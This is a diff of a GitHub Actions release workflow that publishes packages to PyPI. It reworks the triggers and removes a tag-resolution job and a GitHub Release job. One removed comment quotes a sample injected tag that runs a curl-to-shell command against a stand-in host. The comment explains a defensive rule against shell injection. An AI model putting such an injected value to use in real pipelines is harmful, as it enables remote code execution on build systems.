@@ -1,10 +1,15 @@
 name: Release
 
 on:
-  push:
-    tags:
-      - v*
+  # No `push: tags`: release-please pushes tags as a GitHub App, which would
+  # start a second run next to the workflow_call from release-please.yml.
   workflow_call:
+    inputs:
+      tag:
+        description: 'The tag to release (e.g. v0.70.2)'
+        required: true
+        type: string
+  workflow_dispatch:
     inputs:
       tag:
         description: 'The tag to release (e.g. v0.70.2)'
@@ -12,35 +17,8 @@ on:
         type: string
 
 jobs:
-  # Mirrors docker-build-publish.yml: the tag comes from the workflow_call input
-  # when bump-version.yml drives the release, and from the ref when a tag is
-  # pushed by hand.
-  resolve-tag:
-    runs-on: ubuntu-latest
-    # Branches on a string and never touches the token; scope it down explicitly
-    # like the two jobs below rather than inheriting the caller's grant.
-    permissions: {}
-    outputs:
-      tag: ${{ steps.resolve.outputs.tag }}
-    steps:
-      - name: Resolve tag
-        id: resolve
-        # INPUT_TAG is caller-controlled, so it goes through the environment
-        # rather than being interpolated into the script body, where a tag like
-        # `v1"; curl evil.sh | sh; #` would execute (githubactions:S7630).
-        env:
-          INPUT_TAG: ${{ inputs.tag }}
-        run: |
-          if [ -n "$INPUT_TAG" ]; then
-            TAG="$INPUT_TAG"
-          else
-            TAG="${GITHUB_REF#refs/tags/}"
-          fi
-          echo "tag=$TAG" >> $GITHUB_OUTPUT
-
   pypi:
     name: Publish to PyPI
-    needs: resolve-tag
     runs-on: ubuntu-latest
     # Environment and permissions trusted publishing.
     environment:
@@ -53,7 +31,7 @@ jobs:
       - name: Checkout
         uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
         with:
-          ref: ${{ needs.resolve-tag.outputs.tag }}
+          ref: ${{ inputs.tag }}
 
       - name: Install uv
         uses: astral-sh/setup-uv@2a39bcff78b189a5800d31cfcf0205c7a3e8381e # v10.4.1
@@ -97,43 +75,3 @@ jobs:
         run: uv publish --check-url https://pypi.org/simple/ dist/nextcloud_client-*
       - name: Publish nextcloud-mcp-server
         run: uv publish --check-url https://pypi.org/simple/ dist/nextcloud_mcp_server-*
-
-  github-release:
-    name: Create GitHub Release
-    # Gated on pypi: a Release announcing a version that failed to publish would
-    # point users at an install that does not exist.
-    needs: [resolve-tag, pypi]
-    runs-on: ubuntu-latest
-    permissions:
-      contents: write
-    steps:
-      - name: Checkout
-        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
-        with:
-          ref: ${{ needs.resolve-tag.outputs.tag }}
-
-      # The bump commit that the tag points at is the one commitizen wrote the
-      # CHANGELOG entry in, so the section is always present at this ref.
-      - name: Build release notes
-        env:
-          TAG: ${{ needs.resolve-tag.outputs.tag }}
-        run: |
-          set -euo pipefail
-          ./scripts/extract-changelog.sh "$TAG" > notes.md
-          echo "Release notes for $TAG:"
-          cat notes.md
-
-      # `gh release create` fails if the release already exists (e.g. a re-run of
-      # this job), so check first and update instead.
-      - name: Create release
-        env:
-          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
-          TAG: ${{ needs.resolve-tag.outputs.tag }}
-        run: |
-          set -euo pipefail
-          if gh release view "$TAG" >/dev/null 2>&1; then
-            echo "Release $TAG already exists; updating notes."
-            gh release edit "$TAG" --notes-file notes.md
-          else
-            gh release create "$TAG" --title "$TAG" --notes-file notes.md --verify-tag
-          fi
